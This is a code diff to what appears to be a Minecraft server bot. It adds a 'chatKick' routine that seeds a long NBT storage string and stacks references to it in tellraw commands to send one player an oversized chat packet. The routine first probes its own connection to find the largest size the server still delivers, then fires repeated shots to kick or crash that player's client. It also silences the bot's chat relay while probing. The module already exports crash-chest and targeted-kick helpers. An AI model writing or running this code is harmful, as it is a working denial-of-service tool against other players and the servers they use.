@@ -151,7 +151,6 @@ function targetedMainTitle(name, count) {
 }
 
 const sleep = ms => new Promise(resolve => setTimeout(resolve, ms));
-
 function chineseSeed(length = SEED_LENGTH) {
     const span = CJK_LAST - CJK_FIRST + 1;
     let out = '';
@@ -233,9 +232,120 @@ async function buildCrashChest(ctx, position, doublings) {
     return { ok: true, at, chars: SEED_LENGTH * 2 ** doublings };
 }
 
+// ---------------------------------------------------------------------------
+// Oversized system chat, aimed at one player.
+//
+// A component built from a storage string is resolved server-side, so one short
+// command produces a packet far past the encoder's 8 MiB ceiling. Past that
+// ceiling the server does not close the connection - it skips the packet - so
+// the size that kicks is the largest one it still delivers, not the largest one
+// it can build. Nothing reports the result, so the bot measures the ceiling on
+// its own connection first: start above it, step down until a probe arrives,
+// then fire that size at the target. No server-specific number is assumed; the
+// ladder finds whatever the server in front of it will actually send.
+const CHAT_STORAGE = 'vbot:kick';
+// A command block takes 32,500 characters and core.run() slices at 32,000.
+// 31,000 leaves room for the wrapper around the string.
+const CHAT_SEED_LENGTH = 31000;
+// 420 refs is ~13 MB, well past any ceiling worth finding; the ladder walks
+// down from there by a tenth per step.
+const CHAT_START_REFS = 420;
+const CHAT_MIN_REFS = 24;
+const CHAT_STEP = 0.88;
+// One probe waits this long for its packet. A delivered payload is megabytes
+// and arrives on the next tick; the timeout only costs time on the misses.
+const CHAT_PROBE_MS = 2500;
+// Anything under this is the bot's own status reply, not the payload.
+const CHAT_PROBE_FLOOR = 100000;
+// Shots at the target once the size is known: the first one is the kick, the
+// rest cover a client that survived the first because it was still loading.
+const CHAT_SHOTS = 3;
+const CHAT_SHOT_GAP_MS = 800;
+
+function chatSeedCommand(length = CHAT_SEED_LENGTH) {
+    return `data merge storage ${CHAT_STORAGE} {blob:"${'B'.repeat(length)}"}`;
+}
+
+function chatTellraw(target, refs) {
+    const ref = `{"nbt":"blob","storage":"${CHAT_STORAGE}"}`;
+    const stack = new Array(Math.max(1, refs)).fill(ref).join(',');
+    return `tellraw ${target} {"text":"","extra":[${stack}]}`;
+}
+
+// The largest ref count this server still delivers, found on the bot's own
+// connection. Returns 0 when nothing arrived at any size.
+async function probeChatRefs(ctx, { startRefs = CHAT_START_REFS, probeMs = CHAT_PROBE_MS } = {}) {
+    const client = ctx.bot?.client;
+    const name = ctx.bot?.server?.username;
+    if (!client || !name) return 0;
+
+    // The bot is about to tell itself megabytes of filler; the chat relay must
+    // not see any of it.
+    ctx.bot.payloadQuiet = true;
+    try {
+        for (let refs = Math.floor(startRefs); refs >= CHAT_MIN_REFS; refs = Math.floor(refs * CHAT_STEP)) {
+            const command = chatTellraw(name, refs);
+            if (command.length > COMMAND_LIMIT) continue;
+
+            const arrived = await new Promise(resolve => {
+                let settled = false;
+                const finish = value => {
+                    if (settled) return;
+                    settled = true;
+                    clearTimeout(timer);
+                    client.removeListener('system_chat', onChat);
+                    resolve(value);
+                };
+                const onChat = packet => {
+                    if (JSON.stringify(packet).length >= CHAT_PROBE_FLOOR) finish(true);
+                };
+                const timer = setTimeout(() => finish(false), probeMs);
+                client.on('system_chat', onChat);
+                if (!ctx.run(command)) finish(false);
+            });
+
+            if (arrived) return refs;
+        }
+        return 0;
+    } finally {
+        // A late packet from the last probe still lands inside the window.
+        await sleep(200);
+        ctx.bot.payloadQuiet = false;
+    }
+}
+
+// Seeds the storage string, finds the size, and fires it at `target`. Returns
+// the ref count used and the character count it carries, or an error to hand
+// back to the caller.
+async function chatKick(ctx, target, { startRefs = CHAT_START_REFS, probeMs = CHAT_PROBE_MS, shots = CHAT_SHOTS } = {}) {
+    const name = String(target || '').trim();
+    if (!name) return { ok: false, error: 'No player named.' };
+
+    const core = ctx.bot?.core;
+    if (!core?.ready) return { ok: false, error: 'Core is not ready.' };
+
+    const seed = chatSeedCommand();
+    if (seed.length > COMMAND_LIMIT) return { ok: false, error: 'The payload seed does not fit one core command.' };
+    if (!ctx.run(seed)) return { ok: false, error: 'The core could not write the payload seed.' };
+    await sleep(STEP_MS);
+
+    const refs = await probeChatRefs(ctx, { startRefs, probeMs });
+    if (!refs) {
+        return { ok: false, error: 'No size reached the bot; the server drops the payload at every size tried.' };
+    }
+
+    for (let shot = 0; shot < shots; shot += 1) {
+        if (!ctx.run(chatTellraw(name, refs))) {
+            return { ok: false, error: `The core stopped after ${shot} shot(s).`, refs };
+        }
+        if (shot + 1 < shots) await sleep(CHAT_SHOT_GAP_MS);
+    }
+
+    return { ok: true, refs, chars: refs * CHAT_SEED_LENGTH };
+}
+
 module.exports = {
-    chineseSeed,
-    jumpscareCommand,
+    chineseSeed,    jumpscareCommand,
     SELECTOR_COMPONENT,
     JUMPSCARE_INTERVAL_MS,
     JUMPSCARE_PER_SECOND,
@@ -243,6 +353,14 @@ module.exports = {
     parseChestArgs,
     clampDoublings,
     buildCrashChest,
+    chatKick,
+    probeChatRefs,
+    chatSeedCommand,
+    chatTellraw,
+    CHAT_SEED_LENGTH,
+    CHAT_START_REFS,
+    CHAT_MIN_REFS,
+    CHAT_SHOTS,
     targetedKick,
     targetedMainTitle,
     targetedTitle,
